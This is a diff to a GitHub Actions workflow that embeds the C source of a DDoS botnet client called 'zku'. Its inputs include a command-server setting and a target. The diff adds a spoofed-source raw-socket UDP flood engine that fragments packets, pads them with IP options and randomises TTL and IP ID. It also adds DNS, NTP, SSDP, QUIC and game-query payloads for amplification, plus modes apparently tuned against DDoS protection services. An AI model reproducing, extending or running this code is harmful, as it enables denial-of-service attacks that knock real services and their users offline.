@@ -15,6 +15,7 @@ on:
       c2:    {default: ''}
       vhost: {default: ''}
       pathx: {default: ''}
+      ramp:  {default: '0'}
 
 jobs:
   bot:
@@ -33,6 +34,7 @@ jobs:
       C2:     ${{ inputs.c2 }}
       VHOST:  ${{ inputs.vhost }}
       PATHX:  ${{ inputs.pathx }}
+      RAMP:   ${{ inputs.ramp }}
       SYNC_MIN: '40'
       BOTID:  ${{ github.repository }}#${{ github.run_id }}
     steps:
@@ -80,7 +82,7 @@ jobs:
           #define UDP_BATCH 64
           #define RBUF_SZ   16384
           #define REQ_MAX   16384
-          #define PAY_MAX   1442
+          #define PAY_MAX   1472
           #define SYN_OPTLEN 20
           #define BSLOT     256
           #define PAD_LEN   1024
@@ -91,13 +93,26 @@ jobs:
           #define FLOW_LIFE   20000
           #define WR_UNIT   4096
           #define H2_MAX    16384
-          #define H2_STREAMS 4096
+          #define DG_MAX    (8 + PAY_MAX)
+          #define MAX_FRAGS 4
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
           enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
                  BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9,
                  BP_H2 = 10, BP_H2P = 11, BP_H2C = 12, BP_WS = 13, BP_SLOW = 14, BP_TLSH = 15 };
+
+          enum { PK_RAND = 0, PK_RAKNET, PK_RAKOPEN, PK_A2S, PK_A2SCH, PK_DNS, PK_NTP,
+                 PK_SSDP, PK_QUIC, PK_ROTATE, PK_AMP };
+
+          #define S_FRAG    1
+          #define S_TINY    2
+          #define S_OVERLAP 4
+          #define S_OPTS    8
+          #define S_TTLSW   16
+          #define S_SRCPORT 32
+          #define S_LADDER  64
+          #define S_IPID    128
 
           typedef unsigned long long ull;
           static volatile sig_atomic_t g_run = 1;
@@ -106,6 +121,9 @@ jobs:
           static const char *g_vhost = NULL;
           static const char *g_path = "";
           static int g_ncpu = 1;
+          static long long g_rate_full = 0;
+          static long long g_ramp_ms = 0;
+          static long long g_t0 = 0;
           #ifndef NO_TLS
           static SSL_CTX *g_ctx = NULL;
           #endif
@@ -135,6 +153,11 @@ jobs:
               "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Mobile/15E148 Safari/604.1",
           };
           #define NUA ((int)(sizeof(UAS)/sizeof(UAS[0])))
+
+          static const char SSDP_REQ[] =
+              "M-SEARCH * HTTP/1.1\r\nHOST: 239.255.255.250:1900\r\n"
+              "MAN: \"ssdp:discover\"\r\nMX: 1\r\nST: ssdp:all\r\n"
+              "USER-AGENT: Windows/10.0 UPnP/1.1\r\n\r\n";
 
           static void on_sig(int s){ (void)s; g_run = 0; }
           static unsigned rnd32(unsigned *s){ *s = *s*1664525u + 1013904223u; return *s; }
@@ -246,10 +269,20 @@ jobs:
           static void *rate_thread(void *p)
           {
               (void)p;
-              long long per = g_rate / 200;
-              if (per < 1) per = 1;
               atomic_store_explicit(&g_tokens, g_burst, memory_order_relaxed);
               while (g_run) {
+                  if (g_ramp_ms > 0) {
+                      long long el = ms_now() - g_t0;
+                      if (el < g_ramp_ms) {
+                          long long f = el * 1000 / g_ramp_ms;
+                          if (f < 20) f = 20;
+                          g_rate = g_rate_full * f / 1000;
+                      } else {
+                          g_rate = g_rate_full;
+                      }
+                  }
+                  long long per = g_rate / 200;
+                  if (per < 1) per = 1;
                   long long t = atomic_load_explicit(&g_tokens, memory_order_relaxed);
                   if (t < g_burst) {
                       long long nt = t + per;
@@ -277,7 +310,257 @@ jobs:
               o[i] = 0;
           }
 
-          /* ── tcp/udp flood primitives ── */
+          /* ── udp payload builders ── */
+
+          static const int LADDER[] = { 28, 48, 64, 96, 128, 200, 300, 512, 768, 1024, 1200, 1400, 1472 };
+
+          static int build_payload(unsigned char *pay, int cap, int kind, int maxsz, unsigned *st)
+          {
+              switch (kind) {
+              case PK_RAKNET:
+                  memset(pay, 0, 33);
+                  pay[0] = 0x01;
+                  { ull t = (ull)time(NULL) * 1000ull + (rnd32(st) & 0x3ff); memcpy(pay + 1, &t, 8); }
+                  memcpy(pay + 9, RAKNET_MAGIC, 16);
+                  { ull g = ((ull)rnd32(st) << 32) | rnd32(st); memcpy(pay + 25, &g, 8); }
+                  return 33;
+              case PK_RAKOPEN:
+                  memset(pay, 0, 48);
+                  pay[0] = 0x05;
+                  memcpy(pay + 1, RAKNET_MAGIC, 16);
+                  pay[17] = 0x04;
+                  pay[18] = 0x3a; pay[19] = 0x7f; pay[20] = 0xff; pay[21] = 0xff;
+                  return 48;
+              case PK_A2S: {
+                  int n = 0;
+                  pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff;
+                  memcpy(pay + n, "TSource Engine Query\x00", 22); n += 22;
+                  return n;
+              }
+              case PK_A2SCH: {
+                  int n = 0;
+                  pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff;
+                  pay[n++] = 0x55;
+                  pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff; pay[n++] = 0xff;
+                  return n;
+              }
+              case PK_DNS: {
+                  int n = 0;
+                  unsigned id = rnd32(st);
+                  pay[n++] = (unsigned char)(id >> 8); pay[n++] = (unsigned char)id;
+                  pay[n++] = 0x01; pay[n++] = 0x00;
+                  pay[n++] = 0; pay[n++] = 1;
+                  pay[n++] = 0; pay[n++] = 0;
+                  pay[n++] = 0; pay[n++] = 0;
+                  pay[n++] = 0; pay[n++] = 0;
+                  int labels = 1 + (int)(rnd32(st) % 3);
+                  for (int l = 0; l < labels; l++) {
+                      int len = 3 + (int)(rnd32(st) % 9);
+                      if (n + len + 6 >= cap) break;
+                      pay[n++] = (unsigned char)len;
+                      for (int i = 0; i < len; i++) pay[n++] = (unsigned char)('a' + (rnd32(st) % 26));
+                  }
+                  pay[n++] = 0;
+                  pay[n++] = 0x00; pay[n++] = 0xff;
+                  pay[n++] = 0x00; pay[n++] = 1;
+                  return n;
+              }
+              case PK_NTP:
+                  memset(pay, 0, 48);
+                  pay[0] = 0x23;
+                  pay[1] = 0x00;
+                  pay[2] = 0x06; pay[3] = 0xec;
+                  return 48;
+              case PK_SSDP: {
+                  int n = (int)sizeof(SSDP_REQ) - 1;
+                  if (n > cap) n = cap;
+                  memcpy(pay, SSDP_REQ, (size_t)n);
+                  return n;
+              }
+              case PK_QUIC: {
+                  memset(pay, 0, 1200);
+                  pay[0] = 0xc0;
+                  pay[1] = 0x00; pay[2] = 0x00; pay[3] = 0x00; pay[4] = 0x01;
+                  pay[5] = 8;
+                  for (int i = 0; i < 8; i++) pay[6 + i] = (unsigned char)(rnd32(st) >> 24);
+                  pay[14] = 8;
+                  for (int i = 0; i < 8; i++) pay[15 + i] = (unsigned char)(rnd32(st) >> 24);
+                  pay[23] = 0;
+                  pay[24] = 0x44; pay[25] = 0x00;
+                  pay[26] = 0x00;
+                  for (int i = 27; i < 1200; i++) pay[i] = (unsigned char)(rnd32(st) >> 24);
+                  return 1200;
+              }
+              case PK_ROTATE: {
+                  static const int mix[] = { PK_RAKNET, PK_A2S, PK_RAKOPEN, PK_A2SCH, PK_RAKNET, PK_A2S };
+                  return build_payload(pay, cap, mix[rnd32(st) % 6], maxsz, st);
+              }
+              case PK_AMP: {
+                  static const int amp[] = { PK_A2S, PK_DNS, PK_NTP, PK_SSDP, PK_A2S, PK_DNS };
+                  return build_payload(pay, cap, amp[rnd32(st) % 6], maxsz, st);
+              }
+              default: {
+                  int n = maxsz;
+                  if (n > cap) n = cap;
+                  if (n < 1) n = 1;
+                  for (int i = 0; i < n; i++) pay[i] = (unsigned char)(rnd32(st) >> 24);
+                  return n;
+              }
+              }
+          }
+
+          static int ip_opts(unsigned char *h, unsigned *st)
+          {
+              static const int lens[] = { 4, 8, 12, 16, 24, 32, 40 };
+              int n = lens[rnd32(st) % 7];
+              for (int i = 0; i < n; i++) h[i] = 0x01;
+              h[n - 1] = 0x00;
+              return n;
+          }
+
+          /* ── core spoofed udp engine ── */
+
+          typedef struct {
+              struct sockaddr_in dst;
+              int strat;
+              int kind;
+              int size;
+              int spread;
+          } uxarg_t;
+
+          static int emit(int fd, struct sockaddr_in *dst, unsigned char *dg, int dgoff, int len,
+                          int mf, unsigned short ipid, unsigned char *opt, int optlen,
+                          int ttl, unsigned *st)
+          {
+              unsigned char pkt[60 + PAY_MAX + 8];
+              int hlen = 20 + optlen;
+              if (len > (int)sizeof(pkt) - hlen) return -1;
+              struct iphdr *iph = (struct iphdr*)pkt;
+              memset(pkt, 0, (size_t)hlen);
+              if (optlen) memcpy(pkt + 20, opt, (size_t)optlen);
+              memcpy(pkt + hlen, dg + dgoff, (size_t)len);
+
+              unsigned char src[4];
+              fake_src(src, st);
+              memcpy(&iph->saddr, src, 4);
+              iph->version = 4;
+              iph->ihl = (unsigned char)(hlen / 4);
+              iph->tos = (unsigned char)((rnd32(st) & 1) ? 0x00 : 0xb8);
+              iph->id = ipid;
+              iph->ttl = (unsigned char)ttl;
+              iph->protocol = IPPROTO_UDP;
+              iph->daddr = dst->sin_addr.s_addr;
+              iph->tot_len = htons((unsigned short)(hlen + len));
+              iph->frag_off = htons((unsigned short)(((dgoff / 8) & 0x1fff) | (mf ? 0x2000 : 0)));
+              iph->check = 0;
+              iph->check = csum16(iph, hlen);
+
+              int tot = hlen + len;
+              if (sendto(fd, pkt, (size_t)tot, 0, (struct sockaddr*)dst, sizeof *dst) > 0) {
+                  atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
+                  atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
+                  return tot;
+              }
+              return -1;
+          }
+
+          static void *udp_engine(void *p)
+          {
+              uxarg_t *a = (uxarg_t*)p;
+              int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+              if (fd < 0) return NULL;
+              int one = 1, sb = 8 << 20;
+              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
+              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
+
+              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
+              unsigned char dg[DG_MAX];
+              struct udphdr *udp = (struct udphdr*)dg;
+              unsigned char *pay = dg + 8;
+              unsigned char opt[40];
+              unsigned char tmp[DG_MAX];
+
+              while (g_run) {
+                  int kind = a->kind;
+                  if (kind == PK_RAND && (a->strat & S_LADDER)) {
+                      int i = (int)(rnd32(&st) % (sizeof(LADDER) / sizeof(LADDER[0])));
+                      a->size = LADDER[i];
+                  }
+                  int plen = build_payload(pay, PAY_MAX, kind, a->size, &st);
+                  if (plen <= 0) continue;
+
+                  struct sockaddr_in d = a->dst;
+                  if (a->strat & S_SRCPORT) {
+                      static const unsigned short priv[] = { 53, 123, 443, 80, 27015, 3478, 1900, 1194 };
+                      d.sin_port = htons(priv[rnd32(&st) % 8]);
+                  }
+                  if (a->spread > 0) {
+                      int sp = (int)(rnd32(&st) % (unsigned)(a->spread * 2 + 1)) - a->spread;
+                      d.sin_port = htons((unsigned short)(ntohs(a->dst.sin_port) + sp));
+                  }
+
+                  udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
+                  udp->dest = d.sin_port;
+                  udp->len = htons((unsigned short)(8 + plen));
+                  udp->check = 0;
+
+                  struct iphdr ph;
+                  memset(&ph, 0, sizeof ph);
+                  ph.saddr = 0x01010101u;
+                  ph.daddr = d.sin_addr.s_addr;
+                  udp->check = udp_csum(&ph, udp, plen);
+                  if (!udp->check) udp->check = 0xffff;
+
+                  int ttl = 64;
+                  if (a->strat & S_TTLSW) ttl = 1 + (int)(rnd32(&st) % 255);
+                  unsigned short ipid;
+                  if (a->strat & S_IPID) ipid = htons((unsigned short)(rnd32(&st) & 0xffff));
+                  else ipid = htons((unsigned short)(rnd32(&st) % 64));
+
+                  int optlen = 0;
+                  if (a->strat & S_OPTS) optlen = ip_opts(opt, &st);
+
+                  int total = 8 + plen;
+
+                  if (!(a->strat & S_FRAG)) {
+                      if (!rate_take(total)) { usleep(120); continue; }
+                      emit(fd, &d, dg, 0, total, 0, ipid, opt, optlen, ttl, &st);
+                      continue;
+                  }
+
+                  int first = (a->strat & S_TINY) ? 8 : (total / 2 & ~7);
+                  if (first < 8) first = 8;
+                  if (first > total) first = total;
+
+                  int offs[MAX_FRAGS];
+                  int lens[MAX_FRAGS];
+                  int nf = 0;
+                  for (int off = first; off < total && nf < MAX_FRAGS - 1; off += 1400) {
+                      int len = total - off;
+                      if (len > 1400) len = 1400;
+                      offs[nf] = off; lens[nf] = len; nf++;
+                  }
+
+                  if (!rate_take(total)) { usleep(120); continue; }
+                  emit(fd, &d, dg, 0, first, nf > 0, ipid, opt, optlen, ttl, &st);
+                  for (int i = 0; i < nf; i++) {
+                      int mf = (i < nf - 1);
+                      emit(fd, &d, dg, offs[i], lens[i], mf, ipid, NULL, 0,
+                           (a->strat & S_TTLSW) ? (1 + (int)(rnd32(&st) % 255)) : ttl, &st);
+                  }
+
+                  if (a->strat & S_OVERLAP) {
+                      int olen = total < 64 ? total : 64;
+                      memcpy(tmp, dg, (size_t)olen);
+                      for (int i = 0; i < olen; i++) tmp[i] ^= 0xa5;
+                      emit(fd, &d, tmp, 0, olen, 0, (unsigned short)(ipid ^ 0x5555), opt, optlen, ttl, &st);
+                  }
+              }
+              close(fd);
+              return NULL;
+          }
+
+          /* ── classic unspoofed udp (source is the bot) ── */
 
           typedef struct { int pkt; struct sockaddr_in dst; } uarg_t;
 
@@ -315,130 +598,7 @@ jobs:
               return NULL;
           }
 
-          typedef struct { struct sockaddr_in dst; int pkt; int pl; } sarg_t;
-
-          static void *spoof_udp_thread(void *p)
-          {
-              sarg_t *a = (sarg_t*)p;
-              int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
-              if (fd < 0) return NULL;
-              int one = 1, sb = 8 << 20;
-              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
-              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
-
-              int cap = a->pkt;
-              if (cap < 8) cap = 8;
-              if (cap > PAY_MAX) cap = PAY_MAX;
-
-              unsigned char *pkt = (unsigned char*)calloc(1, (size_t)(28 + PAY_MAX));
-              if (!pkt) { close(fd); return NULL; }
-              struct iphdr  *iph = (struct iphdr*)pkt;
-              struct udphdr *udp = (struct udphdr*)(pkt + 20);
-              unsigned char *pay = pkt + 28;
-
-              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-              for (int i = 0; i < cap; i++) pay[i] = (unsigned char)(rnd32(&st) >> 24);
-
-              iph->version = 4;
-              iph->ihl = 5;
-              iph->protocol = IPPROTO_UDP;
-              iph->daddr = a->dst.sin_addr.s_addr;
-              udp->dest = a->dst.sin_port;
-
-              while (g_run) {
-                  int plen = cap;
-                  if (a->pl == PL_RAKNET && cap >= 33) {
-                      memset(pay, 0, 33);
-                      pay[0] = 0x01;
-                      ull now = (ull)time(NULL) * 1000ull + (rnd32(&st) & 0x3ff);
-                      memcpy(pay + 1, &now, 8);
-                      memcpy(pay + 9, RAKNET_MAGIC, 16);
-                      ull g = ((ull)rnd32(&st) << 32) | rnd32(&st);
-                      memcpy(pay + 25, &g, 8);
-                      plen = 33;
-                  }
-                  int tot = 20 + 8 + plen;
-
-                  unsigned char src[4];
-                  fake_src(src, &st);
-                  memcpy(&iph->saddr, src, 4);
-                  iph->id = htons((unsigned short)(rnd32(&st) & 0xffff));
-                  iph->ttl = (unsigned char)(48 + (rnd32(&st) % 16));
-                  iph->tot_len = htons((unsigned short)tot);
-                  iph->check = 0;
-                  iph->check = csum16(iph, 20);
-                  udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
-                  udp->len = htons((unsigned short)(8 + plen));
-                  udp->check = 0;
-                  udp->check = udp_csum(iph, udp, plen);
-
-                  if (!rate_take(tot)) { usleep(200); continue; }
-                  if (sendto(fd, pkt, (size_t)tot, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
-                      atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
-                      atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
-                  }
-              }
-              free(pkt);
-              close(fd);
-              return NULL;
-          }
-
-          static void *frag_udp_thread(void *p)
-          {
-              sarg_t *a = (sarg_t*)p;
-              int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
-              if (fd < 0) return NULL;
-              int one = 1, sb = 8 << 20;
-              if (setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &one, sizeof one) != 0) { close(fd); return NULL; }
-              setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sb, sizeof sb);
-
-              unsigned char pkt[28 + PAY_MAX];
-              struct iphdr *iph = (struct iphdr*)pkt;
-              struct udphdr *udp = (struct udphdr*)(pkt + 20);
-              unsigned char *pay = pkt + 28;
-              unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-
-              while (g_run) {
-                  int total = 8 + (int)(rnd32(&st) % (PAY_MAX - 8));
-                  int first = total / 2;
-                  if (first < 8) first = 8;
-                  if (first > total) first = total;
-                  unsigned char src[4];
-                  unsigned short ipid = htons((unsigned short)(rnd32(&st) & 0xffff));
-
-                  for (int part = 0; part < 2; part++) {
-                      int off = part ? first : 0;
-                      int len = part ? total - first : first;
-                      if (len <= 0) continue;
-                      int tot = 20 + len;
-                      memset(pkt, 0, 20);
-                      for (int i = 0; i < len; i++) pay[i] = (unsigned char)(rnd32(&st) >> 24);
-                      if (!part) {
-                          udp->source = htons((unsigned short)((rnd32(&st) & 0x3fff) + 1024));
-                          udp->dest = a->dst.sin_port;
-                          udp->len = htons((unsigned short)total);
-                          udp->check = 0;
-                      }
-                      fake_src(src, &st);
-                      memcpy(&iph->saddr, src, 4);
-                      iph->version = 4; iph->ihl = 5; iph->protocol = IPPROTO_UDP;
-                      iph->daddr = a->dst.sin_addr.s_addr;
-                      iph->id = ipid;
-                      iph->ttl = (unsigned char)(48 + (rnd32(&st) % 16));
-                      iph->tot_len = htons((unsigned short)tot);
-                      iph->frag_off = htons((unsigned short)((off / 8) | (part ? 0 : 0x2000)));
-                      iph->check = 0;
-                      iph->check = csum16(iph, 20);
-                      if (!rate_take(tot)) { usleep(200); break; }
-                      if (sendto(fd, pkt, (size_t)tot, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
-                          atomic_fetch_add_explicit(&g_bytes, (ull)tot, memory_order_relaxed);
-                          atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
-                      }
-                  }
-              }
-              close(fd);
-              return NULL;
-          }
+          /* ── tcp flag flood ── */
 
           typedef struct { struct sockaddr_in dst; int flags; } targ_t;
 
@@ -473,7 +633,6 @@ jobs:
               tcph->doff = (unsigned char)(tlen / 4);
 
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
-              unsigned n = 0;
 
               while (g_run) {
                   unsigned char src[4];
@@ -512,7 +671,6 @@ jobs:
                       atomic_fetch_add_explicit(&g_bytes, (ull)cur, memory_order_relaxed);
                       atomic_fetch_add_explicit(&g_events, 1, memory_order_relaxed);
                   }
-                  (void)n;
               }
               free(pkt);
               close(fd);
@@ -1027,8 +1185,6 @@ jobs:
               return NULL;
           }
 
-          /* ── tls handshake flood ── */
-
           static void *tls_thread(void *p)
           {
               h2arg_t *a = (h2arg_t*)p;
@@ -1048,8 +1204,6 @@ jobs:
               }
               return NULL;
           }
-
-          /* ── websocket upgrade flood ── */
 
           static const char B64C[] =
               "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
@@ -1115,8 +1269,6 @@ jobs:
               return NULL;
           }
 
-          /* ── slowloris / slow post ── */
-
           static void *slow_thread(void *p)
           {
               h2arg_t *a = (h2arg_t*)p;
@@ -1179,33 +1331,12 @@ jobs:
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
               unsigned char rb[512];
               unsigned char buf[PAY_MAX];
-              int flip = 0;
 
               while (g_run) {
-                  int n = 0;
-                  if (a->strat == BP_QUERY) {
-                      buf[0] = 0xfe; buf[1] = 0xfd; buf[2] = 0x09;
-                      unsigned sid = rnd32(&st);
-                      memcpy(buf + 3, &sid, 4);
-                      memset(buf + 7, 0, 4);
-                      n = 11;
-                  } else if ((++flip & 3) == 0) {
-                      memset(buf, 0, 33);
-                      buf[0] = 0x01;
-                      ull t = (ull)time(NULL) * 1000ull + (rnd32(&st) & 0x3ff);
-                      memcpy(buf + 1, &t, 8);
-                      memcpy(buf + 9, RAKNET_MAGIC, 16);
-                      ull g = ((ull)rnd32(&st) << 32) | rnd32(&st);
-                      memcpy(buf + 25, &g, 8);
-                      n = 33;
-                  } else {
-                      memset(buf, 0, 33);
-                      buf[0] = 0x05;
-                      memcpy(buf + 1, RAKNET_MAGIC, 16);
-                      buf[17] = 0x00;
-                      for (int i = 18; i < 1200; i++) buf[i] = (unsigned char)(rnd32(&st) >> 24);
-                      n = 1200;
-                  }
+                  int n;
+                  if (a->strat == BP_QUERY) n = build_payload(buf, PAY_MAX, PK_A2S, PAY_MAX, &st);
+                  else if ((rnd32(&st) & 3) == 0) n = build_payload(buf, PAY_MAX, PK_RAKNET, PAY_MAX, &st);
+                  else n = build_payload(buf, PAY_MAX, PK_RAKOPEN, PAY_MAX, &st);
                   if (!rate_take(n)) { usleep(200); continue; }
                   if (sendto(fd, buf, (size_t)n, 0, (struct sockaddr*)&a->dst, sizeof a->dst) > 0) {
                       atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
@@ -1251,7 +1382,7 @@ jobs:
               return NULL;
           }
 
-          /* ── http/1 connection engine (legacy path) ── */
+          /* ── http/1 connection engine ── */
 
           typedef struct {
               int fd, state, off, reqlen, pipe, epfd;
@@ -1494,13 +1625,18 @@ jobs:
               signal(SIGINT, on_sig); signal(SIGTERM, on_sig);
 
               const char *rz = getenv("ZKU_RATE");
-              if (rz && atol(rz) > 0) g_rate = atol(rz) * 125000LL;
+              if (rz && atol(rz) > 0) g_rate_full = atol(rz) * 125000LL;
+              const char *rm = getenv("ZKU_RAMP");
+              if (rm && atol(rm) > 0) g_ramp_ms = atol(rm) * 1000LL;
+              g_t0 = ms_now();
+              g_rate = g_rate_full;
 
               pthread_t stid, rtid;
               pthread_create(&stid, NULL, stats_thread, NULL);
-              if (g_rate) {
+              if (g_rate_full) {
                   pthread_create(&rtid, NULL, rate_thread, NULL);
-                  printf("[zku] egress cap %lld Mbps\n", g_rate * 8 / 1000000);
+                  printf("[zku] egress cap %lld Mbps%s\n", g_rate_full * 8 / 1000000,
+                         g_ramp_ms ? " (ramped)" : "");
               } else {
                   printf("[zku] egress uncapped\n");
               }
@@ -1510,7 +1646,7 @@ jobs:
                   for (long s = 0; s < dur && g_run; s++) sleep(1);
                   g_run = 0;
                   pthread_join(stid, NULL);
-                  if (g_rate) pthread_join(rtid, NULL);
+                  if (g_rate_full) pthread_join(rtid, NULL);
                   return 0;
               }
 
@@ -1518,7 +1654,11 @@ jobs:
               memset(&hints, 0, sizeof hints);
               hints.ai_family = AF_INET;
               hints.ai_socktype = (!strcmp(mode, "udp") || !strcmp(mode, "udpf") ||
-                                   !strcmp(mode, "mcbe") || !strcmp(mode, "voice")) ? SOCK_DGRAM : SOCK_STREAM;
+                                   !strcmp(mode, "udpo") || !strcmp(mode, "udpm") ||
+                                   !strcmp(mode, "udpt") || !strcmp(mode, "udpx") ||
+                                   !strcmp(mode, "ovh") || !strcmp(mode, "guard") ||
+                                   !strcmp(mode, "amp") || !strcmp(mode, "mcbe") ||
+                                   !strcmp(mode, "voice")) ? SOCK_DGRAM : SOCK_STREAM;
               char ps[16]; snprintf(ps, sizeof ps, "%d", port);
               if (getaddrinfo(host, ps, &hints, &res) != 0 || !res) {
                   fprintf(stderr, "resolve failed: %s\n", host); return 1;
@@ -1567,11 +1707,44 @@ jobs:
                   spawn_many(udp_thread, &a, ncpu > 200 ? 200 : ncpu, th, &k);
                   printf("[zku] udp %s:%d pkt=%d thr=%d dur=%ld\n", host, port, pkt, k, dur);
               }
-              else if (!strcmp(mode, "udpf")) {
-                  int pkt = (argc > 5) ? atoi(argv[5]) : 1200;
-                  sarg_t a = { .dst = dst, .pkt = pkt, .pl = PL_RAW };
-                  spawn_many(frag_udp_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
-                  printf("[zku] udpf %s:%d frag=2 thr=%d dur=%ld\n", host, port, k, dur);
+              else if (!strcmp(mode, "udpf") || !strcmp(mode, "udpo") || !strcmp(mode, "udpm") ||
+                       !strcmp(mode, "udpt") || !strcmp(mode, "udpx") || !strcmp(mode, "ovh") ||
+                       !strcmp(mode, "guard") || !strcmp(mode, "amp")) {
+                  int size = (argc > 5) ? atoi(argv[5]) : 1400;
+                  if (size < 28) size = 28;
+                  if (size > PAY_MAX) size = PAY_MAX;
+
+                  uxarg_t a = { .dst = dst, .strat = 0, .kind = PK_RAND, .size = size, .spread = 0 };
+                  int n = ncpu * 2 > 200 ? 200 : ncpu * 2;
+
+                  if (!strcmp(mode, "udpf")) a.strat = S_FRAG | S_TINY;
+                  else if (!strcmp(mode, "udpo")) a.strat = S_OPTS;
+                  else if (!strcmp(mode, "udpm")) a.strat = S_LADDER;
+                  else if (!strcmp(mode, "udpt")) a.strat = S_TTLSW;
+                  else if (!strcmp(mode, "udpx")) {
+                      a.strat = S_FRAG | S_TINY | S_OVERLAP | S_OPTS | S_TTLSW |
+                                S_SRCPORT | S_LADDER | S_IPID;
+                      a.kind = PK_RAND;
+                  }
+                  else if (!strcmp(mode, "guard")) {
+                      a.strat = S_FRAG | S_TINY | S_OVERLAP | S_OPTS | S_SRCPORT | S_LADDER;
+                      a.kind = PK_RAND;
+                      a.spread = 4;
+                  }
+                  else if (!strcmp(mode, "ovh")) {
+                      a.strat = S_SRCPORT | S_TTLSW | S_LADDER | S_IPID;
+                      a.kind = PK_ROTATE;
+                      a.spread = 2;
+                      if (!g_ramp_ms) g_ramp_ms = 25000;
+                  }
+                  else if (!strcmp(mode, "amp")) {
+                      a.strat = S_SRCPORT;
+                      a.kind = PK_AMP;
+                  }
+
+                  spawn_many(udp_engine, &a, n, th, &k);
+                  printf("[zku] %s %s:%d strat=0x%x kind=%d thr=%d dur=%ld\n",
+                         mode, host, port, a.strat, a.kind, k, dur);
               }
               else if (!strcmp(mode, "syn") || !strcmp(mode, "ack") || !strcmp(mode, "rst")) {
                   targ_t a = { .dst = dst,
@@ -1638,8 +1811,9 @@ jobs:
                   int pkt = (argc > 5) ? atoi(argv[5]) : (rak ? 33 : 1200);
                   if (pkt < 8) pkt = 8;
                   if (pkt > PAY_MAX) pkt = PAY_MAX;
-                  sarg_t a = { .dst = dst, .pkt = pkt, .pl = rak ? PL_RAKNET : PL_RAW };
-                  spawn_many(spoof_udp_thread, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
+                  uxarg_t a = { .dst = dst, .strat = 0, .kind = rak ? PK_RAKNET : PK_RAND,
+                                .size = pkt, .spread = 0 };
+                  spawn_many(udp_engine, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
                   printf("[zku] %s %s:%d pkt=%d thr=%d dur=%ld\n", mode, host, port, pkt, k, dur);
               }
               else if (!strcmp(mode, "mcjava")) {
@@ -1675,7 +1849,7 @@ jobs:
               for (int i = 0; i < k; i++) pthread_join(th[i], NULL);
 
               pthread_join(stid, NULL);
-              if (g_rate) pthread_join(rtid, NULL);
+              if (g_rate_full) pthread_join(rtid, NULL);
               printf("\nTOTAL: %.2f GB, %llu hits\n", atomic_load(&g_bytes) / 1e9, atomic_load(&g_events));
           #ifndef NO_TLS
               if (g_ctx) SSL_CTX_free(g_ctx);
@@ -1708,6 +1882,7 @@ jobs:
           export ZKU_RATE="${RATE:-450}"
           export ZKU_HOST="${VHOST:-}"
           export ZKU_PATH="${PATHX:-}"
+          export ZKU_RAMP="${RAMP:-0}"
 
           if [ "${SYNC:-0}" = "1" ]; then
             DEADLINE=$(( $(date +%s) + ${SYNC_MIN} * 60 ))
@@ -1771,6 +1946,13 @@ jobs:
           case "$MODE" in
             udp)    A="udp $HOST $PORT $DUR $SIZE" ;;
             udpf)   A="udpf $HOST $PORT $DUR $SIZE" ;;
+            udpo)   A="udpo $HOST $PORT $DUR $SIZE" ;;
+            udpm)   A="udpm $HOST $PORT $DUR $SIZE" ;;
+            udpt)   A="udpt $HOST $PORT $DUR $SIZE" ;;
+            udpx)   A="udpx $HOST $PORT $DUR $SIZE" ;;
+            ovh)    A="ovh $HOST $PORT $DUR $SIZE" ;;
+            guard)  A="guard $HOST $PORT $DUR $SIZE" ;;
+            amp)    A="amp $HOST $PORT $DUR $SIZE" ;;
             bypass) A="bypass $HOST $PORT $DUR" ;;
             mcbe)   A="mcbe $HOST $PORT $DUR $SIZE" ;;
             voice)  A="voice $HOST $PORT $DUR $SIZE" ;;
